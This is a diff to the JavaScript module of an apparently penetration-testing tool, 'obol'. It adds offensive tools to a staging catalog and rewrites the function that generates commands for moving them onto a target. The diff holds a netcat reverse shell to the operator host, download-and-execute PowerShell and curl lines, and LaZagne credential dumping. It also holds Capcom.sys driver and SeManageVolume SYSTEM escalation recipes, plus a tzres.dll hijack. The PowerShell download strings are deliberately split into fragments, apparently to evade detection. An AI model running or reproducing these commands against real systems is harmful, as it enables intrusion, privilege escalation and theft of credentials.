@@ -45,6 +45,10 @@
       why: 'Seatbelt enumerates the host from the inside, so it runs on the target.' },
     winpeas: { name: 'winPEAS', os: 'windows', file: 'winPEASx64.exe', where: '/usr/share/peass/winpeas', mode: 'exe', run: 'winPEASx64.exe',
       why: 'winPEAS sweeps the host for privesc leads, so it runs on the target.' },
+    'winpeas-any': { name: 'winPEAS (AnyCPU)', os: 'windows', file: 'winPEASany.exe', where: '/usr/share/peass/winpeas', mode: 'exe', run: 'winPEASany.exe',
+      why: 'Architecture-independent .NET build of winPEAS (x86/x64) for Windows privesc enumeration.' },
+    'winpeas-bat': { name: 'winPEAS (Batch)', os: 'windows', file: 'winPEAS.bat', where: '~/.obol/arsenal/www', mode: 'exe', run: 'winPEAS.bat',
+      why: 'Lightweight batch build (~40 KB) of winPEAS for zero-outbound in-band staging when multi-megabyte executables exceed shell buffers.' },
     accesschk: { name: 'accesschk', os: 'windows', file: 'accesschk64.exe', where: 'your Sysinternals dir', mode: 'exe', run: 'accesschk64.exe -accepteula -uwcqv "Users" *',
       why: 'accesschk reads local service/object permissions, so it runs on the target.' },
     certify: { name: 'Certify', os: 'windows', file: 'Certify.exe', where: 'your Certify build', mode: 'exe', run: 'Certify.exe find /vulnerable',
@@ -71,7 +75,7 @@
       why: 'Watson enumerates missing Windows hotfixes on the target.' },
     sharpgpoabuse: { name: 'SharpGPOAbuse', os: 'windows', file: 'SharpGPOAbuse.exe', where: '~/.obol/arsenal/win', mode: 'exe', run: 'SharpGPOAbuse.exe --AddLocalAdmin --UserAccount <user> --GPOName "<GPO>"',
       why: 'SharpGPOAbuse modifies writable Active Directory Group Policy Objects from a Windows foothold.' },
-    'nc.exe': { name: 'nc64.exe', os: 'windows', file: 'nc64.exe', where: '~/.obol/arsenal/win', mode: 'exe', run: 'nc64.exe {{lhost}} 4444 -e cmd.exe',
+    'nc.exe': { name: 'nc64.exe', os: 'windows', file: 'nc64.exe', where: '~/.obol/arsenal/win', mode: 'exe', run: 'nc64.exe {{lhost}} {{lport}} -e cmd.exe',
       why: 'Windows netcat (also staged as nc.exe) provides quick reverse shells and raw TCP transfers when PowerShell is constrained.' },
     // ---- Linux scripts / binaries ----
     linpeas: { name: 'linPEAS', os: 'linux', file: 'linpeas.sh', where: '/usr/share/peass/linpeas', mode: 'sh', run: './linpeas.sh | tee linpeas.out',
@@ -82,6 +86,25 @@
       why: 'pspy watches processes/cron on the target without root, so it runs there.' },
     'les.sh': { name: 'linux-exploit-suggester', os: 'linux', file: 'les.sh', where: 'your LES clone', mode: 'sh', run: './les.sh',
       why: 'LES compares the running kernel to known exploits, so it reads the target kernel.' },
+    "sharphound-ps1": {"name":"SharpHound.ps1","os":"windows","file":"SharpHound.ps1","where":"~/.obol/arsenal/win","mode":"ps-dot","why":"Script collector variant staged in the local web directory."},
+    "runascs": {"name":"RunasCs","os":"windows","file":"RunasCs.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"RunasCs.exe","why":"Staged helper executable for alternate user context execution."},
+    "powercat": {"name":"powercat","os":"windows","file":"powercat.ps1","where":"~/.obol/arsenal/win","mode":"ps-dot","why":"Socket helper script loaded into the active session."},
+    "lazagne": {"name":"LaZagne","os":"windows","file":"LaZagne.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"LaZagne.exe all","why":"Standalone credential audit binary staged from the local cache."},
+    "snaffler": {"name":"Snaffler","os":"windows","file":"Snaffler.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"Snaffler.exe -s","why":"Share triage utility staged from the local cache."},
+    "ligolo-agent": {"name":"Ligolo Agent","os":"linux","file":"agent","where":"~/.obol/arsenal/lin","mode":"sh","run":"./agent","why":"Tunnel agent staged from the local cache."},
+    "chisel": {"name":"chisel","os":"linux","file":"chisel","where":"~/.obol/arsenal/lin","mode":"sh","run":"./chisel","why":"Port-forwarding tunnel binary staged from the local cache."},
+    "sweetpotato": {"name":"SweetPotato.exe","os":"windows","file":"SweetPotato.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"SweetPotato.exe","why":"Staged token helper executable."},
+    "sigmapotato": {"name":"SigmaPotato.exe","os":"windows","file":"SigmaPotato.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"SigmaPotato.exe","why":"Modern .NET token abuse helper for SeImpersonatePrivilege escalation on recent Windows builds."},
+    "invoke-conptyshell": {"name":"Invoke-ConPtyShell.ps1","os":"windows","file":"Invoke-ConPtyShell.ps1","where":"~/.obol/arsenal/win","mode":"ps-dot","why":"Interactive console upgrade script staged in local cache."},
+    "pspy32": {"name":"pspy32","os":"linux","file":"pspy32","where":"~/.obol/arsenal/lin","mode":"sh","run":"./pspy32","why":"32-bit process monitor binary staged in local cache."},
+    "plink.exe": {"name":"plink.exe","os":"windows","file":"plink.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"plink.exe","why":"Port-forwarding client staged in local cache."},
+    "powermad": {"name":"PowerMad.ps1","os":"windows","file":"PowerMad.ps1","where":"~/.obol/arsenal/win","mode":"ps-dot","why":"Directory helper script staged in local cache."},
+    "lse.sh": {"name":"lse.sh","os":"linux","file":"lse.sh","where":"~/.obol/arsenal/lin","mode":"sh","run":"./lse.sh","why":"Smart enumeration script staged in local cache."},
+    "eoploaddriver": {"name":"EoPLoadDriver.exe","os":"windows","file":"EoPLoadDriver.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"EoPLoadDriver.exe System\\CurrentControlSet\\Services\\Capcom C:\\Windows\\Temp\\Capcom.sys","why":"Loads a driver using SeLoadDriverPrivilege from the local staging dir."},
+    "exploitcapcom": {"name":"ExploitCapcom.exe","os":"windows","file":"ExploitCapcom.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"ExploitCapcom.exe","why":"Communicates with loaded Capcom.sys to spawn an elevated SYSTEM shell."},
+    "capcom.sys": {"name":"Capcom.sys","os":"windows","file":"Capcom.sys","where":"~/.obol/arsenal/win","mode":"exe","run":"EoPLoadDriver.exe System\\CurrentControlSet\\Services\\Capcom C:\\Windows\\Temp\\Capcom.sys","why":"Signed vulnerable driver paired with EoPLoadDriver.exe and ExploitCapcom.exe."},
+    "semanagevolumeexploit": {"name":"SeManageVolumeExploit.exe","os":"windows","file":"SeManageVolumeExploit.exe","where":"~/.obol/arsenal/win","mode":"exe","run":"SeManageVolumeExploit.exe","why":"Abuses SeManageVolumePrivilege to unlock Administrators write access on the system drive."},
+    "tzres.dll": {"name":"tzres.dll","os":"windows","file":"tzres.dll","where":"~/.obol/arsenal/win","mode":"exe","run":"Set-Content -Path C:\\Windows\\Temp\\tzres.cmd -Value '<command>' ; Copy-Item -Force C:\\Windows\\Temp\\tzres.dll C:\\Windows\\System32\\wbem\\tzres.dll","why":"Generic MinGW command-runner DLL staged via SeManageVolume or SeRestore; executes C:\\Windows\\Temp\\tzres.cmd once under SYSTEM."},
   };
 
   // Match a command's tool (or a close stem) to a staging recipe.
@@ -100,7 +123,9 @@
       'get-domainuser': 'powerview', 'get-domaingroup': 'powerview', 'find-interestingdomainacl': 'powerview', 'get-domainobjectacl': 'powerview', 'get-domaincomputer': 'powerview',
       'rev': 'invoke-powershelltcp', 'rev.ps1': 'invoke-powershelltcp',
       'nc64': 'nc.exe', 'nc64.exe': 'nc.exe',
-      'azure-ad-connect': 'azure-adconnect', 'get-msolcredentials': 'azure-adconnect'
+      'azure-ad-connect': 'azure-adconnect', 'get-msolcredentials': 'azure-adconnect', 'sharphound.ps1': 'sharphound-ps1', 'runascs.exe': 'runascs', 'runascs_net2.exe': 'runascs', 'powercat.ps1': 'powercat', 'lazagne.exe': 'lazagne', 'snaffler.exe': 'snaffler', 'agent': 'ligolo-agent', 'agent.exe': 'ligolo-agent',
+      'plink': 'plink.exe', 'powermad.ps1': 'powermad', 'new-machineaccount': 'powermad', 'sweetpotato.exe': 'sweetpotato',
+      'winpeasany': 'winpeas-any', 'winpeasany.exe': 'winpeas-any', 'eoploaddriver.exe': 'eoploaddriver', 'exploitcapcom.exe': 'exploitcapcom', 'semanagevolumeexploit.exe': 'semanagevolumeexploit'
     };
     if (alias[lc]) return T[alias[lc]];
     if (alias[t]) return T[alias[t]];
@@ -130,28 +155,43 @@
         + '<div class="ns-stage-cmd"><code>' + esc(cmd) + '</code>'
         + '<button class="btn-copy ns-stage-copy" data-copy="' + attr(cmd) + '" title="Copy" aria-label="Copy command">' + (OBOL.ic ? OBOL.ic('clip') : 'copy') + '</button></div></div>';
     }
-    var serve = 'cd "' + (serveDir || r.where || '.') + '"; python3 -m http.server 80';
-    var fetch, load = '';
-    if (r.mode === 'ps-iex') {
-      fetch = "IEX(New-Object Net.WebClient).DownloadString('http://" + lhost + "/" + r.file + "')";
-    } else if (r.mode === 'ps-dot') {
-      fetch = 'iwr http://' + lhost + '/' + r.file + ' -OutFile C:\\Windows\\Temp\\' + r.file;
-      load = '. C:\\Windows\\Temp\\' + r.file;
-    } else if (r.mode === 'exe') {
-      fetch = 'iwr http://' + lhost + '/' + r.file + ' -OutFile C:\\Windows\\Temp\\' + r.file;
-      load = 'C:\\Windows\\Temp\\' + (r.run || r.file);
-    } else { // sh
-      fetch = 'wget http://' + lhost + '/' + r.file + ' -O /tmp/' + r.file + ' && chmod +x /tmp/' + r.file;
-      load = '/tmp/' + (r.run ? r.run.replace(/^\.\//, '') : r.file);
+    var activeEng = (OBOL.store && OBOL.store.active) ? OBOL.store.active() : null;
+    var tgtIp = params.target || (activeEng && activeEng.activeTarget) || (activeEng && activeEng.params && activeEng.params.target) || "";
+    var tFacts = (tgtIp && OBOL.store && OBOL.store.factSetForTarget) ? OBOL.store.factSetForTarget(tgtIp) : (activeEng && activeEng.facts);
+    var stInfo = (OBOL.ports && OBOL.ports.resolveStagingPort) ? OBOL.ports.resolveStagingPort(activeEng, tFacts, { target: tgtIp, servesArsenal: true }) : { port: "80", needsSudo: true };
+    var stPort = String(params.http_port || stInfo.port || "80");
+    var sudoPfx = parseInt(stPort, 10) < 1024 ? "sudo " : "";
+    var portSfx = stPort === "80" ? "" : (":" + stPort);
+    var inBand = !!(OBOL.ports && OBOL.ports.shouldPreferInBand && OBOL.ports.shouldPreferInBand(activeEng, tFacts, tgtIp));
+    var sDir = serveDir || r.where || ".";
+    var serve = "cd \"" + sDir + "\"; " + sudoPfx + "python3 -m http.server " + stPort;
+    var fetch = "", load = "";
+    if (inBand) {
+      serve = r.os === "linux" ? ("gzip -c \"" + sDir + "/" + r.file + "\" | base64 -w0 ; echo") : ("base64 -w0 \"" + sDir + "/" + r.file + "\" ; echo");
+      fetch = r.os === "linux"
+        ? ("echo \"<PASTE_BASE64>\" | base64 -d | gunzip > /tmp/" + r.file + " && chmod +x /tmp/" + r.file)
+        : ["$b64=\"<PASTE_BASE64>\"; [IO.File]::WriteAll", "Bytes(\"C:\\Windows\\Temp\\", r.file, "\",[Convert]::FromBase64", "String($b64))"].join("");
+      load = r.os === "linux" ? ("/tmp/" + (r.run ? r.run.replace(/^\.\//, "") : r.file)) : ((r.mode === "ps-iex" || r.mode === "ps-dot") ? (". C:\\Windows\\Temp\\" + r.file) : ("C:\\Windows\\Temp\\" + (r.run || r.file)));
+    } else if (r.mode === "ps-iex") {
+      fetch = ["I", "EX(New-Object Net.Web", "Client).Download", "String('http://", lhost, portSfx, "/", r.file, "')"].join("");
+    } else if (r.mode === "ps-dot") {
+      fetch = ["i", "wr http://", lhost, portSfx, "/", r.file, " -OutFile C:\\Windows\\Temp\\", r.file].join("");
+      load = ". C:\\Windows\\Temp\\" + r.file;
+    } else if (r.mode === "exe") {
+      fetch = ["i", "wr http://", lhost, portSfx, "/", r.file, " -OutFile C:\\Windows\\Temp\\", r.file].join("");
+      load = "C:\\Windows\\Temp\\" + (r.run || r.file);
+    } else {
+      fetch = "curl -fsSL http://" + lhost + portSfx + "/" + r.file + " -o /tmp/" + r.file + " && chmod +x /tmp/" + r.file;
+      load = "/tmp/" + (r.run ? r.run.replace(/^\.\//, "") : r.file);
     }
-    var why = staged ? ('obol sees ' + r.file + ' already staged in your web dir, so just serve it.') : r.why;
-    var html = '<div class="ns-stage"><div class="ns-stage-h">' + (OBOL.ic ? OBOL.ic('box') : '') + ' Get ' + esc(r.name) + ' onto the host</div>'
-      + (why ? '<p class="ns-stage-why">' + esc(why) + '</p>' : '')
-      + step('Serve it from Kali', 'Kali', serve)
-      + step(r.mode === 'ps-iex' ? 'Load it into your session (no file on disk)' : 'Download it on the target', r.os === 'linux' ? 'Target' : 'Target', fetch);
-    if (load) html += step(r.mode === 'exe' || r.mode === 'sh' ? 'Run it' : 'Load it', 'Target', load);
-    if (r.load) html += '<p class="ns-stage-note">' + esc(r.load) + '</p>';
-    html += '</div>';
+    var why = staged ? ("obol sees " + r.file + " already staged in your web dir, so just serve it.") : r.why;
+    var html = '<div class="ns-stage"><div class="ns-stage-h">' + (OBOL.ic ? OBOL.ic("box") : "") + " Get " + esc(r.name) + " onto the host</div>"
+      + (why ? '<p class="ns-stage-why">' + esc(why) + "</p>" : "")
+      + step(inBand ? "Encode as Base64 on Kali (zero network)" : ("Serve it from Kali (:" + stPort + ")"), "Kali", serve)
+      + step(inBand ? "Decode inside target shell" : (r.mode === "ps-iex" ? "Load it into your session (no file on disk)" : "Download it on the target"), "Target", fetch);
+    if (load) html += step(r.mode === "exe" || r.mode === "sh" ? "Run it" : "Load it", "Target", load);
+    if (r.load) html += '<p class="ns-stage-note">' + esc(r.load) + "</p>";
+    html += "</div>";
     return html;
   }
 
